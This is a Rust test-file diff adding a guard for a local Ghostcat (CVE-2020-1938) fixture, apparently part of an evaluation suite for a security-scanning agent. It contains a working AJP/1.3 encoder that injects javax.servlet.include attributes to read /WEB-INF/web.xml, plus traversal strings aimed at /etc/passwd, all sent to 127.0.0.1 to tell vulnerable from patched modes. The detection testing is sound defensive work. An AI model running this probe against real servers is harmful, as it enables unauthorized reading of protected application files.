@@ -1070,6 +1070,17 @@ fn shipped_suites_parse_and_point_at_real_files() {
             // that fires on any 401.
             "default-secret-clean",
             "default-secret",
+            // The Ghostcat (CVE-2020-1938) pair. `ghostcat` proves the three-leg AJP include
+            // differential is *found* on a connector whose attribute policy honours
+            // `javax.servlet.include.*`; `ghostcat-clean` proves the same agent claims nothing
+            // from the same open connector once the shipped policy refuses the attribute
+            // (measured 9.0.31 default, `unknownAttribute`). The pair is not optional for this
+            // class: the vulnerable shape and the patched shape differ in exactly one answer
+            // (200+descriptor vs 403), so a goal-side suite alone is satisfied by a detector
+            // that fires on any status difference — and the fixture carries no version token or
+            // `Server:` header, so nothing else can tell them apart either.
+            "ghostcat-clean",
+            "ghostcat",
             // The operation-authority pair: `graphql-authority` proves the batched-document escape
             // is *found* (solo refusal + batch element 2 served), `graphql-authority-clean` proves
             // the same agent stays quiet when the handler decides per field. Same fixture, one flag.
@@ -3446,4 +3457,349 @@ fn graphql_authority_fixture_authorizes_per_field_only_in_clean_mode() {
         broken.len(),
         broken.join("\n  ")
     );
+}
+
+// ------------------------------------------------------------------ ghostcat fixture
+//
+// The guard for `tests/fixtures/ajp/server.py`, which is the only fixture in this repo whose
+// subject is NOT an HTTP listener: the class under test (CVE-2020-1938) lives on a raw AJP/1.3
+// forward connector, so the assertions that matter are made with `crate::agent::exec::ajp`'s
+// own encoder — the bytes the agent will actually put on the wire — and with a plain HTTP
+// request, which this port must answer with *nothing*. Booting both modes and pinning every
+// row is what keeps `ghostcat.toml`/`ghostcat-clean.toml` from quietly measuring a fixture
+// instead of a product: if the clean mode ever starts honouring an include, the goal-side
+// suite stops proving anything, and this test fails first.
+//
+// One fixed connector port (8009, the connector's own default) and one mode at a time,
+// deliberately: a `Fixture` holds its child, and two live fixtures cannot share the connector
+// port. Run alongside the suites with `--test-threads=1`.
+
+/// One AJP/1.3 round trip, with an encoder and a parser written *here*.
+///
+/// This is the "stdlib socket client" the guard is required to use, and using it is not
+/// redundancy: it is a second independent implementation of the wire format, so a fixture and
+/// a production encoder that agreed with each other and disagreed with the product could not
+/// both pass this test and the golden-byte tests in `exec::ajp` (which are pinned to bytes
+/// measured out of an unrelated reference client). `exec` is a private module, which is the
+/// other reason the guard cannot reach for `send_forward`.
+///
+/// Returns `(status, body)`. A panic named in the message is a fixture defect, not a suite
+/// failure to tolerate.
+fn ajp_probe(port: u16, serve: &str, attrs: Vec<(String, String)>) -> (u16, Vec<u8>) {
+    use std::io::{Read, Write};
+
+    fn field(v: &str) -> Vec<u8> {
+        let mut out = (v.len() as u16).to_be_bytes().to_vec();
+        out.extend_from_slice(v.as_bytes());
+        out.push(0);
+        out
+    }
+    // The framed message body is `type + payload`; the payload starts at the verb byte.
+    let mut body = vec![0x02u8]; // GET
+    for f in [serve, serve, "127.0.0.1", "localhost", "localhost"] {
+        body.extend(field(f));
+    }
+    body.extend(port.to_be_bytes());
+    body.push(0x00); // is_ssl = false
+    body.extend(1u16.to_be_bytes()); // one header
+    body.extend(field("Host"));
+    body.extend(field("localhost"));
+    for (k, v) in &attrs {
+        body.push(0x0A); // SC_A_REQ_ATTRIBUTE
+        body.extend(field(k));
+        body.extend(field(v));
+    }
+    body.push(0xFF); // exactly one terminator, and NONE before the attributes
+    let mut msg = vec![0x02u8];
+    msg.extend_from_slice(&body);
+    let mut frame = b"\x12\x34".to_vec();
+    frame.extend((msg.len() as u16).to_be_bytes());
+    frame.extend(msg);
+
+    let addr = std::net::SocketAddr::from((Ipv4Addr::LOCALHOST, port));
+    let mut s = TcpStream::connect_timeout(&addr, Duration::from_secs(5))
+        .unwrap_or_else(|e| panic!("connect 127.0.0.1:{port}: {e}"));
+    s.set_read_timeout(Some(Duration::from_secs(10))).unwrap();
+    s.write_all(&frame).unwrap();
+    s.flush().unwrap();
+
+    let mut need = |n: usize| -> Vec<u8> {
+        let mut buf = vec![0u8; n];
+        let mut got = 0usize;
+        while got < n {
+            match s.read(&mut buf[got..]) {
+                Ok(0) => panic!("fixture closed the connection mid-message"),
+                Ok(k) => got += k,
+                Err(e) => panic!("read from the AJP port: {e}"),
+            }
+        }
+        buf
+    };
+    let mut status = 0u16;
+    let mut out: Vec<u8> = Vec::new();
+    loop {
+        let head = need(4);
+        assert_eq!(&head[0..2], b"AB", "an AJP response begins with 0x41 0x42");
+        let len = u16::from_be_bytes([head[2], head[3]]) as usize;
+        let d = need(len);
+        match d[0] {
+            // One body message per frame, exactly as the container flushes them.
+            0x03 => {
+                let n = u16::from_be_bytes([d[1], d[2]]) as usize;
+                out.extend_from_slice(&d[3..3 + n]);
+            }
+            0x04 => {
+                status = u16::from_be_bytes([d[1], d[2]]);
+                // Parse the header block properly rather than skipping it. `exec::ajp`'s
+                // parser (the code the class ships) reads pairs until the 0xFF terminator and
+                // rejects everything else, so a fixture that wrote a *count* word here — the
+                // shape a forward *request* uses — would slip past a lenient reader and reach
+                // the agent as "malformed", i.e. a dead connector. It did exactly that once.
+                let mut q = 3usize;
+                let mut found = 0usize;
+                while q < d.len() && d[q] != 0xFF {
+                    let hl = u16::from_be_bytes([d[q], d[q + 1]]) as usize;
+                    q += 2 + hl + 1;
+                    let vl = u16::from_be_bytes([d[q], d[q + 1]]) as usize;
+                    q += 2 + vl + 1;
+                    found += 1;
+                    assert!(q <= d.len(), "header block runs past the message");
+                }
+                assert_eq!(
+                    d.get(q),
+                    Some(&0xFF),
+                    "the response header block must end on a single 0xFF terminator"
+                );
+                assert_eq!(found, 1, "the fixture sends exactly one header");
+                let text = String::from_utf8_lossy(&d[3..q]).into_owned();
+                assert!(
+                    text.contains("Content-Type"),
+                    "the header block must name its content type: {text:?}"
+                );
+            }
+            0x05 => return (status, out),
+            other => panic!("unexpected AJP message type {other}"),
+        }
+    }
+}
+
+#[test]
+fn ajp_fixture_leaks_only_the_include_and_only_in_defect_mode() {
+    let script = crate_root().join("tests/fixtures/ajp/server.py");
+    let dir = std::env::temp_dir().join(format!("rh-eval-ajp-{}", std::process::id()));
+    std::fs::create_dir_all(&dir).unwrap();
+    let port = 8009u16;
+    // The container's only 2xx route. The differential is served on it because an ordinary
+    // forward is answered by the app's own filter chain, so the baseline leg needs a path the
+    // container serves 2xx (see `attacks/ghostcat.rs::plan_probe`).
+    let serve = "/";
+    let xml = "ajp-xml";
+    let ru = "javax.servlet.include.request_uri";
+    let pi = "javax.servlet.include.path_info";
+    let sp = "javax.servlet.include.servlet_path";
+    let inc = |target: &str, served: &str| {
+        vec![
+            (sp.to_string(), String::new()),
+            (pi.to_string(), target.to_string()),
+            (ru.to_string(), served.to_string()),
+        ]
+    };
+
+    // ---- defect: the shipped attribute pattern honours javax.servlet.include.*  ----
+    let defect_log = dir.join("defect.log");
+    let Some(fx) = start_fixture(
+        &script,
+        &defect_log,
+        &[
+            "--mode".into(),
+            "defect".into(),
+            "--ajp-port".into(),
+            "8009".into(),
+        ],
+    ) else {
+        return; // no usable python3: skipping is allowed, and only that
+    };
+    let base = fx.url();
+    let read = |path: &str| -> (u16, usize) {
+        let body = reqwest::blocking::Client::builder()
+            .timeout(Duration::from_secs(5))
+            .build()
+            .unwrap()
+            .get(format!("{base}{path}"))
+            .send()
+            .unwrap();
+        let st = body.status().as_u16();
+        (st, body.text().unwrap().len())
+    };
+    // The HTTP half of the differential, in the mode where the AJP half works.
+    let (idx, _) = read("/");
+    let (xml_http, xml_http_len) = read("/WEB-INF/web.xml");
+    assert_eq!(idx, 200, "the served path is an ordinary 200 over HTTP");
+    assert_eq!(
+        xml_http, 404,
+        "the protected path must stay refused over the HTTP listener ({xml_http_len}B read)"
+    );
+    // `/health` names the mode, so a suite failure can be read without the fixture's log.
+    let health: serde_json::Value = reqwest::blocking::get(format!("{base}/health"))
+        .unwrap()
+        .json()
+        .unwrap();
+    assert_eq!(health["mode"], "defect");
+    assert_eq!(health["protected_body"], "<web-app");
+
+    // leg 1: attribute-free forward -> the home page, not a descriptor.
+    let (baseline_status, baseline) = ajp_probe(port, serve, vec![]);
+    assert_eq!(baseline_status, 200);
+    let baseline_head = String::from_utf8_lossy(&baseline).into_owned();
+    assert!(
+        !baseline_head.trim_start().starts_with("<?xml"),
+        "an attribute-free forward must not read as a descriptor"
+    );
+    // leg 2: the control. Including the page that is being served returns that page.
+    let (control_status, control) = ajp_probe(port, serve, inc(serve, serve));
+    assert_eq!(control_status, 200);
+    assert_eq!(
+        control, baseline,
+        "the include SHAPE must not change the answer by itself"
+    );
+    // leg 3: the read. Same shape, different attribute value.
+    let (primary_status, primary) = ajp_probe(port, serve, inc("/WEB-INF/web.xml", serve));
+    assert_eq!(primary_status, 200);
+    let text = String::from_utf8_lossy(&primary).into_owned();
+    assert!(
+        text.trim_start().starts_with("<?xml"),
+        "{}",
+        &text[..60.min(text.len())]
+    );
+    assert!(text.contains("<web-app"), "the descriptor's root element");
+    assert_ne!(primary, baseline, "the differential is the finding");
+    // Loud, so this guard can never pass by returning early: the three measured numbers are
+    // the same triple `ghostcat.toml` documents.
+    eprintln!(
+        "ghostcat fixture (defect): baseline 200/{}B control {control_status}/{}B \
+         primary {primary_status}/{}B; HTTP /WEB-INF/web.xml 404",
+        baseline.len(),
+        control.len(),
+        primary.len()
+    );
+    // Nothing on this fixture identifies a product. The suites claim the class is decided by
+    // the three legs, and the planner claims the transport is chosen from the operator's goal
+    // text; both claims are only true if there is no banner to read instead, in either mode.
+    let no_identity = |where_: &str, bytes: &[u8]| {
+        let s = String::from_utf8_lossy(bytes).into_owned();
+        for token in [
+            "Apache", "apache", "Tomcat", "tomcat", "9.0.3", "Coyote", "Server:",
+        ] {
+            assert!(
+                !s.contains(token),
+                "{where_} carries the identity token {token:?}: {}",
+                &s[..120.min(s.len())]
+            );
+        }
+    };
+    no_identity("defect baseline body", &baseline);
+    no_identity("defect include body", &primary);
+    assert!(
+        primary.len() < baseline.len(),
+        "the descriptor ({}B) is a different document than the home page ({}B)",
+        primary.len(),
+        baseline.len()
+    );
+
+    // fact 4: every traversal shape is refused, and carries no file bytes at all.
+    for shape in [
+        "/WEB-INF/../../etc/passwd",
+        "/WEB-INF/..;/etc/passwd",
+        "/WEB-INF/....//etc/passwd",
+        "/WEB-INF/..%2f..%2fetc/passwd",
+        "/WEB-INF/%2e%2e/%2e%2e/etc/passwd",
+    ] {
+        let (st, rb) = ajp_probe(port, serve, inc(shape, serve));
+        let b = String::from_utf8_lossy(&rb).into_owned();
+        assert_eq!(st, 500, "{shape} must be the normalization refusal");
+        assert!(
+            b.contains("normalized to [null]"),
+            "{shape}: {}",
+            &b[..80.min(b.len())]
+        );
+        assert!(!b.contains("root:"), "{shape} leaked passwd-shaped bytes");
+        assert!(!b.contains("<web-app"), "{shape} leaked the descriptor");
+        no_identity("defect traversal refusal", b.as_bytes());
+    }
+    // The protected path asked for *without* an include stays refused on this transport too:
+    // the leak is the include, not the connector.
+    let (no_attrs_status, _) = ajp_probe(port, "/WEB-INF/web.xml", vec![]);
+    assert_eq!(no_attrs_status, 404, "no include attribute, no read");
+    // An HTTP request to the connector port gets NO bytes: it is not an HTTP listener.
+    assert!(
+        http_on_raw_port(port).is_empty(),
+        "the AJP port answered an HTTP request with valid HTTP"
+    );
+    drop(fx);
+
+    // ---- clean: the patched default policy (measured 9.0.31, `unknownAttribute`) ----
+    let clean_log = dir.join("clean.log");
+    let Some(fx) = start_fixture(
+        &script,
+        &clean_log,
+        &[
+            "--mode".into(),
+            "clean".into(),
+            "--ajp-port".into(),
+            "8009".into(),
+        ],
+    ) else {
+        panic!("the clean mode must boot: the FP suite depends on it");
+    };
+    let base = fx.url();
+    let (baseline2_status, _) = ajp_probe(port, serve, vec![]);
+    assert_eq!(
+        baseline2_status, 200,
+        "the patched connector is still open and still serves ordinary forwards"
+    );
+    let (primary2_status, primary2) = ajp_probe(port, serve, inc("/WEB-INF/web.xml", serve));
+    assert_eq!(
+        primary2_status, 403,
+        "the include attribute must be refused by policy in clean mode"
+    );
+    assert!(
+        !String::from_utf8_lossy(&primary2)
+            .into_owned()
+            .contains("<web-app"),
+        "clean mode leaked the descriptor"
+    );
+    // Any other attribute is refused too (the pattern is closed, not merely include-free).
+    let (odd_status, _) = ajp_probe(port, serve, vec![("x-some-attr".into(), "1".into())]);
+    assert_eq!(odd_status, 403);
+    no_identity("clean refusal body", &primary2);
+    eprintln!(
+        "ghostcat fixture (clean): baseline {baseline2_status}/include {primary2_status}\
+         /unknown-attr {odd_status}"
+    );
+    let (xml_http2, _) = {
+        let r = reqwest::blocking::get(format!("{base}/WEB-INF/web.xml")).unwrap();
+        (r.status().as_u16(), 0usize)
+    };
+    assert_eq!(xml_http2, 404, "the HTTP half never changes between modes");
+    assert!(http_on_raw_port(port).is_empty());
+    drop(fx);
+
+    let _ = std::fs::remove_dir_all(&dir);
+    let _ = xml;
+}
+
+/// Send a real HTTP/1.1 request to a raw port and return the bytes that came back (empty = the
+/// connection was closed with no reply, which is the only acceptable answer from an AJP
+/// connector).
+fn http_on_raw_port(port: u16) -> Vec<u8> {
+    use std::io::{Read, Write};
+    let addr = std::net::SocketAddr::from((Ipv4Addr::LOCALHOST, port));
+    let Ok(mut s) = TcpStream::connect_timeout(&addr, Duration::from_secs(3)) else {
+        return Vec::new();
+    };
+    let _ = s.write_all(b"GET / HTTP/1.1\r\nHost: 127.0.0.1\r\nConnection: close\r\n\r\n");
+    let _ = s.set_read_timeout(Some(Duration::from_secs(3)));
+    let mut buf = Vec::new();
+    let _ = s.read_to_end(&mut buf);
+    buf
 }
